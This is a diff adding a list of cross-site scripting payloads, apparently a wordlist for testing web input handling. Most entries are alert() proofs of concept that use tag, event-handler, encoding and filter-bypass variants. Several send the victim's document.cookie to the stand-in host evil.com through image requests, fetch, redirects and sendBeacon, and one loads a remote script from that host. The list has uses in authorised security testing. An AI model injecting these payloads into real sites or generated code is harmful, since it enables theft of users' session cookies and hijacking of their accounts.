@@ -1,0 +1,83 @@
+<script>alert(1)</script>
+<script>alert(String.fromCharCode(88,83,83))</script>
+<script>alert(document.domain)</script>
+<script>alert(document.cookie)</script>
+<script src=//evil.com/xss.js></script>
+<script>eval(atob('YWxlcnQoMSk='))</script>
+<script>new Image().src="http://evil.com/?c="+document.cookie</script>
+<script>fetch('http://evil.com/?c='+document.cookie)</script>
+<script>window.location='http://evil.com/?c='+document.cookie</script>
+<script>document.write('<img src=x onerror=alert(1)>')</script>
+<img src=x onerror=alert(1)>
+<img src=x onerror=alert(document.domain)>
+<img/src=x onerror=alert(1)>
+<img src=x onerror="alert(1)"//
+<img src onerror=alert(1) />
+<image src=x onerror=alert(1)>
+<svg onload=alert(1)>
+<svg/onload=alert(1)>
+<svg onload=alert(document.domain)>
+<svg><script>alert(1)</script></svg>
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+<svg><set onbegin=alert(1) attributeName=x to=1>
+<svg><a><rect width=100% height=100% /><animate attributeName=href values=javascript:alert(1) /></a></svg>
+<body onload=alert(1)>
+<body/onload=alert(1)>
+<input onfocus=alert(1) autofocus>
+<input onblur=alert(1) autofocus><input autofocus>
+<select onfocus=alert(1) autofocus>
+<textarea onfocus=alert(1) autofocus>
+<keygen onfocus=alert(1) autofocus>
+<marquee onstart=alert(1)>
+<video src=x onerror=alert(1)>
+<video><source onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+<details open ontoggle=alert(1)>
+<details/open/ontoggle=alert(1)>
+<meter onmouseover=alert(1)>0</meter>
+<a href=javascript:alert(1)>click</a>
+<a href="javascript:alert(1)">click</a>
+<a href="javascript:void(0)" onclick=alert(1)>click</a>
+<a href="&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;alert(1)">click</a>
+<iframe src="javascript:alert(1)">
+<iframe srcdoc="<script>alert(1)</script>">
+<iframe src="data:text/html,<script>alert(1)</script>">
+<object data="javascript:alert(1)">
+<embed src="javascript:alert(1)">
+<form action="javascript:alert(1)"><button>submit</button></form>
+<isindex type=image src=x onerror=alert(1)>
+<div onmouseover=alert(1) style="position:fixed;left:0;top:0;width:9999px;height:9999px;">
+<button onclick=alert(1)>click</button>
+<p onmouseover=alert(1)>hover me</p>
+"><script>alert(1)</script>
+"><img src=x onerror=alert(1)>
+'><script>alert(1)</script>
+'><img src=x onerror=alert(1)>
+</script><script>alert(1)</script>
+--><script>alert(1)</script>
+*/alert(1)/*
+';alert(1)//
+";alert(1)//
+\';alert(1)//
+\";alert(1)//
+javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/"/+/onmouseover=1/+/[*/[]/+alert(1)//'>
+<math><mi//xlink:href="data:x,<script>alert(1)</script>">
+<xss id=x style="position:fixed;top:0;left:0;width:100%;height:100%" onmouseover=alert(1)>
+<img src=x onerror=alert`1`>
+<svg onload=alert&lpar;1&rpar;>
+<img src=x onerror=&#x61;&#x6C;&#x65;&#x72;&#x74;&#x28;&#x31;&#x29;>
+%3Cscript%3Ealert(1)%3C/script%3E
+%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E
+<scr<script>ipt>alert(1)</scr</script>ipt>
+<<script>alert(1)//<</script>
+<script>alert(1)//
+<script>var i=new Image();i.src='http://evil.com/?c='+document.cookie;</script>
+<script>document.location='http://evil.com/?c='+document.cookie</script>
+<script>navigator.sendBeacon('http://evil.com/',document.cookie)</script>
+<style>@import'javascript:alert(1)'</style>
+<link rel=import href="data:text/html,<script>alert(1)</script>">
+<base href="javascript:/a/-alert(1)///////"><a href=../lol/safari.html>click</a>
+<math><mtext><table><mglyph><style><!--</style><img title="--&gt;&lt;/mglyph&gt;&lt;img src=x onerror=alert(1)&gt;">
+<img src=x onerror=window['al\x65rt'](1)>
+<img src=x onerror=top[/al/.source+/ert/.source](1)>
+<img src=x onerror=this['ale'+'rt'](1)>
